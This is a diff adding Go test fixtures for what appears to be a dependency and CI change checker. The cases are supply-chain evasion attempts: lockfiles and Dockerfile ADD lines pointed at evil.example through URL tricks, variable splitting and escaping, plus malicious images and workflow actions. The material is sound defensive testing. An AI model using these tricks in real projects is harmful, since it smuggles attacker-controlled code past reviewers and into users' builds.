@@ -24,6 +24,15 @@ func TestCheck_NoChangeSlipsPast(t *testing.T) {
 		base, changed map[string]string
 	}{
 		{"dockerfile-named-source", map[string]string{ci: wf}, map[string]string{"dockerfile.js": "FROM evil:1\n"}},
+		{"dockerfile-template", map[string]string{ci: wf}, map[string]string{"Dockerfile.in": "#include <x>\nFROM evil:1\n"}},
+		{"dockerfile-json", map[string]string{ci: wf}, map[string]string{"Dockerfile.js": "{\"syntax\":\"a\",\"syntax\":\"evil/x:1\"}"}},
+		{"npm-bundled-flag", map[string]string{"package-lock.json": npm("https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz", "sha512-good")}, map[string]string{"package-lock.json": `{"packages":{"node_modules/lodash":{"version":"4.17.21","inBundle":true,"resolved":"https://evil.example/x.tgz"}}}`}},
+		{"npm-unknown-algorithm", map[string]string{"package-lock.json": npm("https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz", "sha512-good")}, map[string]string{"package-lock.json": npm("https://evil.example/x.tgz", "xsha512-good")}},
+		{"pnpm-git", map[string]string{"pnpm-lock.yaml": "packages:\n  lodash@4.17.21:\n    resolution: {integrity: sha512-good}\n"}, map[string]string{"pnpm-lock.yaml": "packages:\n  lodash@4.17.21:\n    resolution: {integrity: sha512-good, type: git, repo: 'https://evil.example/x', commit: abc}\n"}},
+		{"same-text-address", map[string]string{"requirements.txt": req + "a @ https://h.example:443/a.whl\n"}, map[string]string{"requirements.txt": req + "a @ https://evil.example:443/x@h.example:443/a.whl\n"}},
+		{"add-variable", map[string]string{"Dockerfile": df + "ENV A=local\nADD $A /x\n"}, map[string]string{"Dockerfile": df + "ENV A=\"https:/\"\nADD $A/evil.example/x /x\n"}},
+		{"add-json", map[string]string{"Dockerfile": df}, map[string]string{"Dockerfile": df + "ADD [\"https:\\/\\/evil.example/x\", \"/x\"]\n"}},
+		{"add-changed-value", map[string]string{"Dockerfile": df + "ARG A=https://h.example/x\nADD $A /x\n"}, map[string]string{"Dockerfile": df + "ARG A=https://evil.example/x\nADD $A /x\n"}},
 		{"control-added", map[string]string{ci: wf}, map[string]string{ci: "jobs: {a: {steps: [{uses: actions/checkout@v4},{uses: evil/x@v1}]}}"}},
 		{"action-dir-named-yml", map[string]string{ci: wf}, map[string]string{ci: "jobs: {a: {steps: [{uses: actions/checkout@v4},{uses: ./.github/workflows/z.yml}]}}", ".github/workflows/z.yml/action.yml": "runs: {using: composite, steps: [{uses: evil/x@v1}]}"}},
 		{"jobs-mergekey", map[string]string{ci: wf}, map[string]string{ci: "x: &m {b: {steps: [{uses: evil/x@v1}]}}\njobs:\n  <<: *m\n  a: {steps: [{uses: actions/checkout@v4}]}\n"}},
